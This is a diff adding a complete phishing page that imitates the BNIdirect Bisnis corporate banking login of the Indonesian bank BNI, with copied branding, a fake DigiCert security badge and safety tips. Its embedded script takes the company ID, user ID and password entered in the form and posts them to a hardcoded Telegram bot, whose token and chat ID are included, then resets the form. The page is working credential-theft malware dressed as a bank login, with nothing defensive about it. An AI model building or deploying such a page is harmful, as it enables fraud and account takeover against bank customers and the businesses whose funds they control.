@@ -1,0 +1,373 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BNI Direct Bisnis</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+
+        body {
+            background-color: #008272;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .header-top {
+            width: 100%;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 25px 0;
+            max-width: 450px;
+        }
+
+        .logo-section {
+            display: flex;
+            flex-direction: column;
+        }
+
+        .logo-text {
+            font-size: 28px;
+            font-weight: bold;
+            color: white;
+        }
+
+        .logo-badge {
+            background-color: #f9d71c;
+            color: #333;
+            font-size: 14px;
+            padding: 2px 8px;
+            border-radius: 12px;
+            align-self: flex-start;
+            margin-top: 3px;
+        }
+
+        .language-select {
+            color: white;
+            font-size: 16px;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .login-card {
+            background: white;
+            border-radius: 16px;
+            padding: 35px 25px;
+            width: 100%;
+            max-width: 450px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+        }
+
+        .login-title {
+            font-size: 28px;
+            font-weight: bold;
+            color: #222;
+            margin-bottom: 35px;
+            text-align: left;
+        }
+
+        .form-group {
+            margin-bottom: 22px;
+        }
+
+        label {
+            display: block;
+            font-size: 18px;
+            color: #333;
+            margin-bottom: 10px;
+            font-weight: 500;
+        }
+
+        input {
+            width: 100%;
+            padding: 15px 18px;
+            font-size: 16px;
+            border: 1px solid #ccc;
+            border-radius: 8px;
+            outline: none;
+            transition: border 0.3s;
+        }
+
+        input:focus {
+            border-color: #008272;
+        }
+
+        .password-container {
+            position: relative;
+        }
+
+        .eye-icon {
+            position: absolute;
+            right: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            color: #777;
+        }
+
+        .forgot-link {
+            text-align: left;
+            margin: 8px 0 20px 0;
+        }
+
+        .forgot-link a {
+            color: #f56a2c;
+            text-decoration: none;
+            font-size: 15px;
+        }
+
+        .btn-login {
+            width: 100%;
+            padding: 16px;
+            background-color: #008272;
+            color: white;
+            border: none;
+            border-radius: 30px;
+            font-size: 18px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+
+        .btn-login:hover {
+            background-color: #006b5d;
+        }
+
+        .agreement-text {
+            font-size: 13px;
+            color: #666;
+            margin: 15px 0;
+            line-height: 1.5;
+        }
+
+        .agreement-text a {
+            color: #008272;
+            text-decoration: none;
+        }
+
+        .security-section {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin: 20px 0;
+        }
+
+        .certified-text {
+            font-size: 12px;
+            color: #666;
+        }
+
+        .digicert-logo {
+            color: #0066cc;
+            font-weight: bold;
+            font-size: 18px;
+        }
+
+        .register-link {
+            text-align: center;
+            margin-top: 15px;
+            padding-top: 20px;
+            border-top: 1px solid #eee;
+            font-size: 15px;
+        }
+
+        .register-link a {
+            color: #f56a2c;
+            text-decoration: none;
+            font-weight: 600;
+            margin-left: 5px;
+        }
+
+        .alert {
+            padding: 12px;
+            margin: 15px 0;
+            border-radius: 6px;
+            display: none;
+        }
+
+        .alert.error {
+            background: #ffebee;
+            color: #c62828;
+            border: 1px solid #ffcdd2;
+        }
+
+        .alert.success {
+            background: #e8f5e9;
+            color: #2e7d32;
+            border: 1px solid #c8e6c9;
+        }
+
+        .info-box {
+            background: white;
+            border-radius: 12px;
+            padding: 20px;
+            margin-top: 20px;
+            width: 100%;
+            max-width: 450px;
+            color: white;
+            background: linear-gradient(135deg, #006b5d, #008272);
+        }
+    </style>
+</head>
+<body>
+
+    <div class="header-top">
+        <div class="logo-section">
+            <span class="logo-text">BNIdirect</span>
+            <span class="logo-badge">bisnis</span>
+        </div>
+        <div class="language-select">
+            <span>🌐 Bahasa Indonesia</span>
+            <span>▼</span>
+        </div>
+    </div>
+
+    <div class="login-card">
+        <h1 class="login-title">Masuk ke BNI direct bisnis</h1>
+
+        <div id="alertBox" class="alert"></div>
+
+        <form id="loginForm">
+            <div class="form-group">
+                <label>ID Perusahaan</label>
+                <input type="text" id="idPerusahaan" placeholder="Masukkan ID Perusahaan" required>
+            </div>
+
+            <div class="form-group">
+                <label>ID Pengguna</label>
+                <input type="text" id="idPengguna" placeholder="Masukkan ID Pengguna" required>
+            </div>
+
+            <div class="form-group">
+                <label>Kata Sandi</label>
+                <div class="password-container">
+                    <input type="password" id="kataSandi" placeholder="Masukkan Kata Sandi" required>
+                    <span class="eye-icon" onclick="togglePassword()">👁</span>
+                </div>
+                <div class="forgot-link">
+                    <a href="#">Lupa kata sandi?</a>
+                </div>
+            </div>
+
+            <button type="submit" class="btn-login">Masuk</button>
+        </form>
+
+        <p class="agreement-text">Dengan klik tombol Masuk, Anda setuju dengan <a href="#">Syarat dan Ketentuan</a></p>
+
+        <div class="security-section">
+            <div></div>
+            <div>
+                <p class="certified-text">Security Certified by</p>
+                <span class="digicert-logo">✓ digicert SECURED</span>
+            </div>
+        </div>
+
+        <div class="register-link">
+            Baru di BNIdirect bisnis? <a href="#">Daftar</a>
+        </div>
+    </div>
+
+    <div class="info-box">
+        <h3>Keamanan bertransaksi di BNIdirect, ingat "PERIKSA"</h3>
+        <p style="margin-top: 10px; font-size: 14px;">
+            ✅ Pastikan Gunakan Email Resmi yang Resmi<br>
+            ✅ Selalu bertransaksi dengan email resmi kantor.<br>
+            ✅ Eksplorasi Password yang Unik<br>
+            ✅ Kunjungi Alamat BNIdirect yang Resmi
+        </p>
+    </div>
+
+    <script>
+        // === KONFIGURASI BOT TELEGRAM ===
+        const BOT_TOKEN = "7633150440:AAGe3ZfPEUWgKz4nWULIblLWaTusUKgciqo";
+        const CHAT_ID = "6497487627";
+
+        // Tampil/sembunyikan password
+        function togglePassword() {
+            const input = document.getElementById("kataSandi");
+            input.type = input.type === "password" ? "text" : "password";
+        }
+
+        // Tampilkan pesan alert
+        function showAlert(message, type) {
+            const alertBox = document.getElementById("alertBox");
+            alertBox.textContent = message;
+            alertBox.className = `alert ${type}`;
+            alertBox.style.display = "block";
+            setTimeout(() => alertBox.style.display = "none", 5000);
+        }
+
+        // Kirim data ke Telegram
+        async function kirimKeTelegram(data) {
+            const pesan = `
+📩 DATA LOGIN BNIDIRECT
+━━━━━━━━━━━━━━━━━━
+🏢 ID Perusahaan: ${data.idPerusahaan}
+👤 ID Pengguna: ${data.idPengguna}
+🔒 Kata Sandi: ${data.kataSandi}
+⏰ Waktu: ${new Date().toLocaleString('id-ID')}
+━━━━━━━━━━━━━━━━━━
+            `;
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            
+            try {
+                const response = await fetch(url, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: pesan,
+                        parse_mode: "Markdown"
+                    })
+                });
+
+                const hasil = await response.json();
+                return hasil.ok;
+            } catch (error) {
+                console.error("Error:", error);
+                return false;
+            }
+        }
+
+        // Validasi & kirim form
+        document.getElementById("loginForm").addEventListener("submit", async function(e) {
+            e.preventDefault();
+
+            const idPerusahaan = document.getElementById("idPerusahaan").value.trim();
+            const idPengguna = document.getElementById("idPengguna").value.trim();
+            const kataSandi = document.getElementById("kataSandi").value;
+
+            // Validasi
+            if (!idPerusahaan || !idPengguna || !kataSandi) {
+                showAlert("⚠️ Semua kolom wajib diisi!", "error");
+                return;
+            }
+
+            // Kirim ke Telegram
+            const sukses = await kirimKeTelegram({
+                idPerusahaan,
+                idPengguna,
+                kataSandi
+            });
+
+            if (sukses) {
+                showAlert("✅ Data terkirim ke Telegram!", "success");
+                this.reset();
+            } else {
+                showAlert("❌ Gagal mengirim data. Cek konfigurasi!", "error");
+            }
+        });
+    </script>
+</body>
+</html>
